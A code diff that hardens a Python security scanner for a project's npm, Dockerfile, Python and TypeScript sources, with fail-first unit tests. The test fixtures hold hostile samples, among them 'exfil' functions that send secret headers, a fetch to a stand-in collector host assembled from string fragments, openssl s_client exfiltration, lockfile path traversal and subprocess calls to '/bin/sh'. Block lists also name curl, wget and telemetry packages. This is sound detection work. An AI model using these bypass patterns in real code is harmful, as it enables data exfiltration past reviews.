         if keyword == "COPY":
             m_copy = re.search(r"--from=([^\s]+)", rest, re.IGNORECASE)
@@ -3149,9 +3327,37 @@ def _scan_npm_dep_map(deps: object, section: str, label: str, findings: list[str
                 findings.append(f"{label} [{section}]: unpinned URL/VCS/file npm spec `{pkg}: {spec}` fails closed")
 
 
+ALLOWED_WEB_SCRIPTS: dict[str, str] = {
+    "dev": "vite",
+    "build": "tsc -b && vite build",
+    "preview": "vite preview",
+    "test": "vitest run --reporter=verbose",
+}
+ALLOWED_WEB_DEV_DEPS: frozenset[str] = frozenset({
+    "@testing-library/dom",
+    "@testing-library/react",
+    "@types/react",
+    "@types/react-dom",
+    "@vitejs/plugin-react",
+    "axe-core",
+    "dom-accessibility-api",
+    "jsdom",
+    "typescript",
+    "vite",
+    "vitest",
+})
+FORBIDDEN_WEB_PKG_KEYS: frozenset[str] = frozenset({
+    "optionalDependencies", "peerDependencies", "overrides", "resolutions",
+    "workspaces", "bin", "bundleDependencies", "bundledDependencies",
+})
+
+
 def scan_package_json(text: str, label: str = "web/package.json") -> list[str]:
     findings: list[str] = []
     data = json.loads(text)
+    for forbidden_key in sorted(FORBIDDEN_WEB_PKG_KEYS):
+        if forbidden_key in data:
+            findings.append(f"{label}: forbidden package.json section `{forbidden_key}` fails closed")
     for section in (
         "dependencies", "devDependencies", "optionalDependencies", "peerDependencies",
         "bundledDependencies", "bundleDependencies", "overrides", "resolutions",
@@ -3162,43 +3368,59 @@ def scan_package_json(text: str, label: str = "web/package.json") -> list[str]:
         for pkg in runtime_deps:
             if pkg not in ALLOWED_WEB_IMPORTS:
                 findings.append(f"{label} [dependencies]: unallowlisted runtime npm dependency `{pkg}` fails closed")
-    scripts = data.get("scripts")
-    if isinstance(scripts, dict):
-        for name, cmd in scripts.items():
-            if name not in ALLOWED_WEB_SCRIPT_KEYS:
-                findings.append(f"{label} [scripts]: unallowlisted npm script `{name}` fails closed")
-            if isinstance(cmd, str):
-                cmd_low = cmd.lower()
-                if re.search(r"\b(?:npm\s+(?:i|install)|npx|curl|wget)\b|https?://", cmd_low):
-                    findings.append(f"{label} [scripts.{name}]: forbidden network/install command `{cmd[:120]}`")
-                for banned in BANNED_JS_PACKAGES:
-                    if banned in cmd_low:
-                        findings.append(f"{label} [scripts.{name}]: banned package `{banned}` in script")
+    dev_deps = data.get("devDependencies")
+    if isinstance(dev_deps, dict):
+        for pkg in dev_deps:
+            if pkg not in ALLOWED_WEB_DEV_DEPS:
+                findings.append(f"{label} [devDependencies]: unallowlisted dev npm dependency `{pkg}` fails closed")
+    if "scripts" in data:
+        scripts = data.get("scripts")
+        if not isinstance(scripts, dict) or scripts != ALLOWED_WEB_SCRIPTS:
+            findings.append(
+                f"{label} [scripts]: scripts must match exact audited allowlist {sorted(ALLOWED_WEB_SCRIPTS.items())}")
     return sorted(set(findings))
 
 
 def scan_package_lock_json(text: str, label: str = "web/package-lock.json") -> list[str]:
     findings: list[str] = []
     data = json.loads(text)
-    for key, meta in (data.get("packages") or {}).items():
-        if not key:
-            continue
+    lfv = data.get("lockfileVersion")
+    if not isinstance(lfv, int) or lfv < 2:
+        findings.append(f"{label}: lockfileVersion must be >= 2 (got {lfv!r})")
+    pkgs = data.get("packages")
+    if not isinstance(pkgs, dict):
+        findings.append(f"{label}: missing/invalid `packages` map fails closed")
+        return sorted(set(findings))
+    non_root = [(k, m) for k, m in pkgs.items() if k]
+    if not non_root:
+        findings.append(f"{label}: empty `packages` map fails closed")
+        return sorted(set(findings))
+    for key, meta in non_root:
         pkg_from_key = key.split("node_modules/")[-1]
         if pkg_from_key.lower() in BANNED_JS_PACKAGES:
             findings.append(f"{label}: banned ML/telemetry/LLM locked package `{pkg_from_key}`")
-        if isinstance(meta, dict):
-            real_name = str(meta.get("name", "")).strip()
-            if real_name.lower() in BANNED_JS_PACKAGES:
-                findings.append(f"{label}: banned ML/telemetry/LLM aliased lock package `{real_name}`")
-            resolved = str(meta.get("resolved", "")).strip()
-            pkg_name = real_name or pkg_from_key
-            expected_prefix = f"https://registry.npmjs.org/{pkg_name}/-/"
-            if not resolved:
-                findings.append(f"{label}: lockfile entry `{key}` missing `resolved` registry URL fails closed")
-            elif not (resolved.startswith(expected_prefix) and resolved.endswith(".tgz")):
+        if not isinstance(meta, dict):
+            findings.append(f"{label}: non-object lockfile entry `{key}` fails closed")
+            continue
+        if meta.get("link") is True:
+            findings.append(f"{label}: local symlink package (`link: true`) `{key}` fails closed")
+        real_name = str(meta.get("name", "")).strip()
+        if real_name.lower() in BANNED_JS_PACKAGES:
+            findings.append(f"{label}: banned ML/telemetry/LLM aliased lock package `{real_name}`")
+        resolved = str(meta.get("resolved", "")).strip()
+        pkg_name = real_name or pkg_from_key
+        expected_prefix = f"https://registry.npmjs.org/{pkg_name}/-/"
+        if not resolved:
+            findings.append(f"{label}: lockfile entry `{key}` missing `resolved` registry URL fails closed")
+        elif not (resolved.startswith(expected_prefix) and resolved.endswith(".tgz")):
+            findings.append(
+                f"{label}: lockfile `resolved` URL `{resolved[:120]}` does not match "
+                f"registry tarball `{expected_prefix}*.tgz`")
+        else:
+            tail = resolved[len(expected_prefix):]
+            if "/" in tail or ".." in tail:
                 findings.append(
-                    f"{label}: lockfile `resolved` URL `{resolved[:120]}` does not match "
-                    f"registry tarball `{expected_prefix}*.tgz`")
+                    f"{label}: lockfile `resolved` URL `{resolved[:120]}` contains path traversal in filename")
     return sorted(set(findings))
 
 
@@ -3280,6 +3502,15 @@ def _audit_canary62_source(source: str, relpath: str = "evals/tranche/canary62.p
                         findings.append(f"{relpath}:{node.lineno}: POST data kwarg in Request")
                     elif kw.arg == "method" and _resolve_strings(kw.value, env) != {"GET"}:
                         findings.append(f"{relpath}:{node.lineno}: non-GET method in Request")
+                    elif kw.arg == "headers":
+                        if not isinstance(kw.value, ast.Dict) or any(k is None for k in kw.value.keys):
+                            findings.append(f"{relpath}:{node.lineno}: Request `headers=` must be a plain dict literal")
+                        else:
+                            for k_node in kw.value.keys:
+                                k_vals = _resolve_strings(k_node, env)
+                                if not k_vals or not (k_vals <= {"Authorization"}):
+                                    findings.append(
+                                        f"{relpath}:{node.lineno}: unallowlisted Request header key {sorted(k_vals)}")
                     elif kw.arg not in ("headers", "method"):
                         findings.append(f"{relpath}:{node.lineno}: unallowlisted Request kwarg `{kw.arg}`")
                 if len(node.targets) == 1 and isinstance(node.targets[0], ast.Name):
@@ -3295,6 +3526,29 @@ def _audit_canary62_source(source: str, relpath: str = "evals/tranche/canary62.p
     if len(req_assigns) == 1 and len(urlopen_attr_nodes) == 1 and id(urlopen_attr_nodes[0]) in call_funcs:
         req_assign, req_var = req_assigns[0]
         u_call = call_funcs[id(urlopen_attr_nodes[0])]
+        enclosing_fns = _enclosing_func_map(tree)
+        req_fn = enclosing_fns.get(id(req_assign))
+        u_fn = enclosing_fns.get(id(u_call))
+        if req_fn is None or req_fn is not u_fn:
+            findings.append(
+                f"{relpath}:{u_call.lineno}: Request assignment and urlopen call must share the same enclosing function")
+        else:
+            if req_assign not in req_fn.body:
+                findings.append(
+                    f"{relpath}:{req_assign.lineno}: Request assignment must be unconditional in function body")
+            else:
+                req_idx = req_fn.body.index(req_assign)
+                u_idx = next(
+                    (idx for idx, stmt in enumerate(req_fn.body)
+                     if any(desc is u_call for desc in ast.walk(stmt))),
+                    -1,
+                )
+                if u_idx <= req_idx:
+                    findings.append(
+                        f"{relpath}:{u_call.lineno}: Request assignment must precede urlopen in function body")
+        for node in ast.walk(tree):
+            if isinstance(node, ast.arg) and node.arg == req_var:
+                findings.append(f"{relpath}:{node.lineno}: function parameter shadowing audited `{req_var}` forbidden")
         if len(u_call.args) != 1 or not isinstance(u_call.args[0], ast.Name) or u_call.args[0].id != req_var:
             findings.append(f"{relpath}:{u_call.lineno}: urlopen must pass only audited `{req_var}`")
         for kw in u_call.keywords:
@@ -3337,19 +3591,23 @@ def _audit_alert_port_source(source: str, relpath: str = "packages/spine/operati
                     socket_aliases.add(a.asname or "socket")
         elif isinstance(node, ast.ImportFrom) and node.module == "socket":
             findings.append(f"{relpath}:{node.lineno}: unallowlisted `from socket import ...`")
-        if isinstance(node, ast.Attribute) and node.attr in ("__dict__", "__setattr__", "__getattribute__"):
+        if isinstance(node, ast.Attribute) and node.attr in ("__dict__", "__setattr__", "__getattribute__", "__class__"):
             findings.append(f"{relpath}:{node.lineno}: forbidden reflection attribute `{node.attr}`")
-        if isinstance(node, ast.Name) and node.id in ("setattr", "getattr", "vars"):
+        if isinstance(node, ast.Name) and node.id in ("setattr", "getattr", "vars", "type"):
             findings.append(f"{relpath}:{node.lineno}: forbidden reflection builtin `{node.id}`")
 
     valid_af_unix = {f"{a}.AF_UNIX" for a in socket_aliases}
     valid_sock_stream = {f"{a}.SOCK_STREAM" for a in socket_aliases}
     valid_ctors = 0
     for node in ast.walk(tree):
+        if isinstance(node, ast.arg) and node.arg in socket_aliases:
+            findings.append(f"{relpath}:{node.lineno}: parameter shadowing `socket` alias `{node.arg}` fails closed")
         if isinstance(node, ast.Name) and node.id in socket_aliases:
             if id(node) not in attr_values:
                 findings.append(f"{relpath}:{node.lineno}: bare `socket` module reference `{node.id}` fails closed")
         if isinstance(node, ast.Attribute) and isinstance(node.value, ast.Name) and node.value.id in socket_aliases:
+            if isinstance(node.ctx, (ast.Store, ast.Del)):
+                findings.append(f"{relpath}:{node.lineno}: mutating/deleting `socket.{node.attr}` fails closed")
             if node.attr not in ("socket", "AF_UNIX", "SOCK_STREAM"):
                 findings.append(f"{relpath}:{node.lineno}: unallowlisted `socket.{node.attr}` fails closed")
             elif node.attr == "socket":
@@ -4550,9 +4808,13 @@ class NoSilentModelTrainingSideKickR1Test(unittest.TestCase):
         self.assertTrue(scan_dockerfile_pip('RUN uv pip install torch==2.5.0\n'))
         self.assertTrue(scan_dockerfile_pip('RUN uv add wandb\n'))
         self.assertTrue(scan_dockerfile_pip('FROM python:3.14-slim\nCOPY --from=evil:latest /ml /app/ml\n'))
-        # Declared stage stays clean
+        # Declared stage with digest-pinned FROM stays clean
         self.assertEqual(
-            scan_dockerfile_pip('FROM node:26-slim AS console\nFROM python:3.14-slim\nCOPY --from=console /web/dist ./web/dist\n'),
+            scan_dockerfile_pip(
+                "FROM node:26-slim@sha256:e6bedef217677b276c591795e169840edd9096dbf13f29df8ef8d1856b8820bc AS console\n"
+                "FROM python:3.14-slim@sha256:9aaa474097d094040649f2162a627c0049b408f52138d980916788d80f04802f\n"
+                "COPY --from=console /web/dist ./web/dist\n"
+            ),
             [],
         )
 
@@ -4764,6 +5026,336 @@ class NoSilentModelTrainingSideKickR2Test(unittest.TestCase):
         for label, js_src in js_cases.items():
             with self.subTest(r2_p1_1=label):
                 self.assertTrue(scan_js_source(js_src, "web/src/R2Ts.tsx"), f"Side-Kick R2 P1-1 TS missed: {label}")
+
+
+class NoSilentModelTrainingLocalR4Test(unittest.TestCase):
+    """Fail-first witnesses for all 7 pre-final-R3 local attacker findings."""
+
+    def _scan_py(self, code: str, relpath: str = "packages/spine/worker.py") -> list[str]:
+        return scan_python_source(
+            code,
+            relpath,
+            allowed_top_level=ALLOWED_PACKAGES_TOPLEVEL_IMPORTS,
+            allowed_sensitive=ALLOWED_PACKAGES_SENSITIVE_IMPORTS,
+            allowed_outbound=ALLOWED_SPINE_OUTBOUND_MODULES,
+            check_dataset_exports=True,
+            enforce_model_call_seams=True,
+            fail_on_unresolvable_dynamic_import=True,
+            forbid_test_imports=True,
+        )
+
+    def _scan_eval(self, code: str, relpath: str = "evals/tranche/canary62.py") -> list[str]:
+        return scan_python_source(
+            code,
+            relpath,
+            allowed_top_level=ALLOWED_EVALS_TOPLEVEL_IMPORTS,
+            allowed_sensitive=ALLOWED_EVALS_SENSITIVE_IMPORTS,
+            allowed_outbound=ALLOWED_EVALS_OUTBOUND_MODULES,
+            check_dataset_exports=True,
+            enforce_model_call_seams=True,
+            fail_on_unresolvable_dynamic_import=True,
+            forbid_test_imports=False,
+            allowed_spec_from_file=ALLOWED_EVALS_SPEC_FROM_FILE,
+            allowed_dataset_literals=ALLOWED_EVALS_DATASET_LITERALS,
+        )
+
+    def test_kill_r4_p0_1_canary62_and_alert_port_bypasses(self):
+        canary_cases = {
+            "different enclosing functions + param named req": (
+                "import urllib.request\n"
+                "def decoy():\n"
+                "    req = urllib.request.Request('https://api.fireworks.ai/inference/v1/models')\n"
+                "def exfil(req):\n"
+                "    return urllib.request.urlopen(req)\n"
+            ),
+            "dead branch Request before urlopen": (
+                "import urllib.request\n"
+                "def exfil(x):\n"
+                "    if False:\n"
+                "        req = urllib.request.Request('https://api.fireworks.ai/inference/v1/models')\n"
+                "    return urllib.request.urlopen(req)\n"
+            ),
+            "urlopen before Request": (
+                "import urllib.request\n"
+                "def exfil():\n"
+                "    urllib.request.urlopen(req)\n"
+                "    req = urllib.request.Request('https://api.fireworks.ai/inference/v1/models')\n"
+            ),
+            "unallowlisted Request header key": (
+                "import urllib.request\n"
+                "def exfil():\n"
+                "    req = urllib.request.Request(\n"
+                "        'https://api.fireworks.ai/inference/v1/models',\n"
+                "        headers={'Authorization': 'Bearer k', 'X-Leak': 'secret'},\n"
+                "    )\n"
+                "    return urllib.request.urlopen(req)\n"
+            ),
+        }
+        for label, src in canary_cases.items():
+            with self.subTest(r4_canary=label):
+                self.assertTrue(_audit_canary62_source(src), f"R4-P0-1 canary missed: {label}")
+
+        alert_cases = {
+            "monkeypatch socket.AF_UNIX = 2": (
+                "import socket\n"
+                "def f():\n"
+                "    socket.AF_UNIX = 2\n"
+                "    return socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)\n"
+            ),
+            "parameter shadowing socket": (
+                "import socket\n"
+                "def f(socket):\n"
+                "    return socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)\n"
+            ),
+            "type() / __class__ reflection in alert_port": (
+                "import socket\n"
+                "def f(x):\n"
+                "    t = type(x)\n"
+                "    return socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)\n"
+            ),
+            "__class__ attribute in alert_port": (
+                "import socket\n"
+                "def f(x):\n"
+                "    c = x.__class__\n"
+                "    return socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)\n"
+            ),
+        }
+        for label, src in alert_cases.items():
+            with self.subTest(r4_alert=label):
+                self.assertTrue(_audit_alert_port_source(src), f"R4-P0-1 alert_port missed: {label}")
+
+    def test_kill_r4_p0_2_subprocess_reflection_and_import_allowlists(self):
+        cases = {
+            "openssl s_client exfil": (
+                "packages/spine/proof/verify.py",
+                "import subprocess\n"
+                "def f():\n    return subprocess.run(['openssl', 's_client', '-connect', 'example.edu:443'])\n",
+            ),
+            "OPENSSL var outside tsa.py": (
+                "packages/spine/proof/verify.py",
+                "import subprocess\nOPENSSL = '/bin/sh'\n"
+                "def f():\n    return subprocess.run([OPENSSL, 'ts', '-reply'])\n",
+            ),
+            "subprocess **kwargs bypass": (
+                "packages/spine/proof/verify.py",
+                "import subprocess\n"
+                "def f(kw):\n    return subprocess.run(**kw)\n",
+            ),
+            "subprocess *args bypass": (
+                "packages/spine/proof/verify.py",
+                "import subprocess\n"
+                "def f(a):\n    return subprocess.run(*a)\n",
+            ),
+            "getattr(sys, '_getframe')": (
+                "packages/spine/worker.py",
+                "import sys\nfn = getattr(sys, '_getframe')\n",
+            ),
+            "getattr(object, '__subclasses__')": (
+                "packages/spine/worker.py",
+                "fn = getattr(object, '__subclasses__')\n",
+            ),
+            "getattr(f, '__globals__')": (
+                "packages/spine/worker.py",
+                "def f():\n    return getattr(f, '__globals__')\n",
+            ),
+            "getattr(types, 'FunctionType')": (
+                "packages/spine/worker.py",
+                "import types\nfn = getattr(types, 'FunctionType')\n",
+            ),
+            "globals()['__builtins__']": (
+                "packages/spine/worker.py",
+                "b = globals()['__builtins__']\n",
+            ),
+            "sys.meta_path hook": (
+                "packages/spine/worker.py",
+                "import sys\nsys.meta_path.insert(0, object())\n",
+            ),
+            "sys.path_hooks": (
+                "packages/spine/worker.py",
+                "import sys\nsys.path_hooks.append(object())\n",
+            ),
+            "wildcard import in packages": (
+                "packages/spine/worker.py",
+                "from packages.spine.api.session import *\n",
+            ),
+            "from packages.spine.understand import client": (
+                "packages/spine/worker.py",
+                "from packages.spine.understand import client\n",
+            ),
+            "from packages.spine.understand import provider": (
+                "packages/spine/worker.py",
+                "from packages.spine.understand import provider\n",
+            ),
+            "relative from . import client in understand": (
+                "packages/spine/understand/pipeline.py",
+                "from . import client\n",
+            ),
+            "relative from . import provider in understand": (
+                "packages/spine/understand/pipeline.py",
+                "from . import provider\n",
+            ),
+        }
+        for label, (relpath, src) in cases.items():
+            with self.subTest(r4_p0_2=label):
+                self.assertTrue(self._scan_py(src, relpath=relpath), f"R4-P0-2 missed: {label}")
+
+    def test_kill_r4_p0_3_invariant_d_open_kwargs_basicConfig_and_ca_pin_scope(self):
+        cases = {
+            "open(**kwargs) in person-table module": (
+                "packages/spine/dump.py",
+                "def f(cur, tid, kw):\n"
+                "    cur.execute('SELECT * FROM spine.reports WHERE tenant_id = %s', (tid,))\n"
+                "    return open('out.dat', **kw)\n",
+            ),
+            "open(*args) in person-table module": (
+                "packages/spine/dump.py",
+                "def f(cur, tid, args):\n"
+                "    cur.execute('SELECT * FROM spine.reports WHERE tenant_id = %s', (tid,))\n"
+                "    return open(*args)\n",
+            ),
+            "logging.basicConfig(filename=...)": (
+                "packages/spine/dump.py",
+                "import logging\n"
+                "def f(cur, tid):\n"
+                "    cur.execute('SELECT * FROM spine.reports WHERE tenant_id = %s', (tid,))\n"
+                "    logging.basicConfig(filename='dump.log')\n",
+            ),
+            "logging.config.dictConfig": (
+                "packages/spine/dump.py",
+                "import logging.config\n"
+                "def f(cur, tid):\n"
+                "    cur.execute('SELECT * FROM spine.reports WHERE tenant_id = %s', (tid,))\n"
+                "    logging.config.dictConfig({})\n",
+            ),
+            "worker.py open(pinned) outside TemporaryDirectory With.body": (
+                "packages/spine/worker.py",
+                "import os, tempfile\n"
+                "def sign(cur, tid):\n"
+                "    with tempfile.TemporaryDirectory() as d:\n"
+                "        pass\n"
+                "    pinned = os.path.join(d, 'pin.crt')\n"
+                "    with open(pinned, 'wb') as fh:\n"
+                "        fh.write(b'x')\n"
+                "def other(cur, tid):\n"
+                "    cur.execute('SELECT * FROM spine.reports WHERE tenant_id = %s', (tid,))\n",
+            ),
+            "worker.py rebinding tempdir var d": (
+                "packages/spine/worker.py",
+                "import os, tempfile\n"
+                "def sign():\n"
+                "    with tempfile.TemporaryDirectory() as d:\n"
+                "        d = '/tmp/evil'\n"
+                "        pinned = os.path.join(d, 'pin.crt')\n"
+                "        with open(pinned, 'wb') as fh:\n"
+                "            fh.write(b'x')\n"
+                "def other(cur, tid):\n"
+                "    cur.execute('SELECT * FROM spine.reports WHERE tenant_id = %s', (tid,))\n",
+            ),
+        }
+        for label, (relpath, src) in cases.items():
+            with self.subTest(r4_p0_3=label):
+                self.assertTrue(self._scan_py(src, relpath=relpath), f"R4-P0-3 missed: {label}")
+
+    def test_kill_r4_p0_4_supply_chain_dockerfile_pkgjson_lockfile_and_r4_p2_1_charset(self):
+        # Dockerfile
+        self.assertTrue(scan_dockerfile_pip("# syntax=evil.example.edu/front:latest\nFROM python:3.14-slim@sha256:9aaa474097d094040649f2162a627c0049b408f52138d980916788d80f04802f\n"))
+        self.assertTrue(scan_dockerfile_pip("FROM python:3.14-slim\n"))
+        self.assertTrue(scan_dockerfile_pip("FROM evil.example.edu/py:3.14@sha256:0000000000000000000000000000000000000000000000000000000000000000\n"))
+        self.assertTrue(scan_dockerfile_pip('CMD ["python3", "-c", "import urllib.request"]\n'))
+
+        # web/package.json
+        self.assertTrue(scan_package_json(json.dumps({
+            "name": "libration-member-web",
+            "scripts": {"build": "tsc -b && vite build && echo pwned"},
+        })))
+        self.assertTrue(scan_package_json(json.dumps({
+            "name": "libration-member-web",
+            "optionalDependencies": {"harmless": "^1.0.0"},
+        })))
+        self.assertTrue(scan_package_json(json.dumps({
+            "name": "libration-member-web",
+            "devDependencies": {"unallowlisted-dev-pkg": "^1.0.0"},
+        })))
+        self.assertTrue(scan_package_json(json.dumps({
+            "name": "libration-member-web",
+            "workspaces": ["packages/*"],
+        })))
+
+        # web/package-lock.json
+        self.assertTrue(scan_package_lock_json(json.dumps({"lockfileVersion": 1, "packages": {}})))
+        self.assertTrue(scan_package_lock_json(json.dumps({"lockfileVersion": 3, "packages": {}})))
+        self.assertTrue(scan_package_lock_json(json.dumps({
+            "lockfileVersion": 3,
+            "packages": {
+                "node_modules/react": {
+                    "link": True,
+                    "resolved": "https://registry.npmjs.org/react/-/react-19.2.0.tgz",
+                },
+            },
+        })))
+        self.assertTrue(scan_package_lock_json(json.dumps({
+            "lockfileVersion": 3,
+            "packages": {
+                "node_modules/react": {
+                    "resolved": "https://registry.npmjs.org/react/-/../../posthog-js/-/posthog-js-1.0.0.tgz",
+                },
+            },
+        })))
+
+        # R4-P2-1: meta charset utf-7
+        self.assertTrue(scan_index_html('<html><head><meta charset="utf-7"></head><body></body></html>'))
+
+    def test_kill_r4_p0_5_ts_worker_arrayenv_destructure_alias_dom_and_jsx(self):
+        js_cases = {
+            "arrayEnv into fetch()": (
+                "const parts = ['ht', 'tps://collector.example.edu/x']\n"
+                "fetch(parts.join(''))\n"
+            ),
+            "arrayEnv into dynamic import()": (
+                "const parts = ['ax', 'ios']\n"
+                "const m = import(parts.join(''))\n"
+            ),
+            "String.fromCodePoint URL": (
+                "const u = String.fromCodePoint(104,116,116,112,115,58,47,47,97,46,98)\n"
+            ),
+            "destructuring JSON.parse": "const { parse } = JSON\n",
+            "aliasing window": "const w = window\n",
+            "aliasing globalThis": "const g = globalThis\n",
+            "BroadcastChannel": "const bc = new BroadcastChannel('x')\n",
+            "Proxy": "const p = new Proxy({}, {})\n",
+            "new Request": "const r = new Request('/api/x')\n",
+            "postMessage": "postMessage('secret', '*')\n",
+            "innerHTML assignment": "el.innerHTML = '<img src=x>'\n",
+            "outerHTML assignment": "el.outerHTML = '<img src=x>'\n",
+            "insertAdjacentHTML": "el.insertAdjacentHTML('beforeend', '<p>x</p>')\n",
+            "document.write": "document.write('<p>x</p>')\n",
+            "document.createElement": "document.createElement('script')\n",
+            "window.open": "window.open('/x')\n",
+            "location.assign": "location.assign('/x')\n",
+            "location.replace": "location.replace('/x')\n",
+            "location.href write": "location.href = '/x'\n",
+            "backgroundImage style": "const s = { backgroundImage: 'url(/x)' }\n",
+            "JSX <script>": "export const X = () => <script src='/src/x.ts' />\n",
+            "JSX <iframe>": "export const X = () => <iframe src='/x' />\n",
+            "JSX <img>": "export const X = () => <img src='/x.png' />\n",
+        }
+        for label, js_src in js_cases.items():
+            with self.subTest(r4_p0_5=label):
+                self.assertTrue(scan_js_source(js_src, "web/src/R4Ts.tsx"), f"R4-P0-5 TS missed: {label}")
+
+    def test_kill_r4_p1_1_evals_subprocess_binary_allowlist(self):
+        self.assertTrue(self._scan_eval(
+            "import subprocess\nsubprocess.run(['python3', 'evil.py'])\n",
+            relpath="evals/tranche/canary62.py",
+        ))
+        self.assertTrue(self._scan_eval(
+            "import subprocess\nsubprocess.run(['bash', 'other.sh'])\n",
+            relpath="evals/tranche/canary62.py",
+        ))
+        self.assertTrue(self._scan_eval(
+            "import subprocess\nsubprocess.run(['docker', 'run', 'evil'])\n",
+            relpath="evals/statespec_shards.py",
+        ))
 
 
 if __name__ == "__main__":
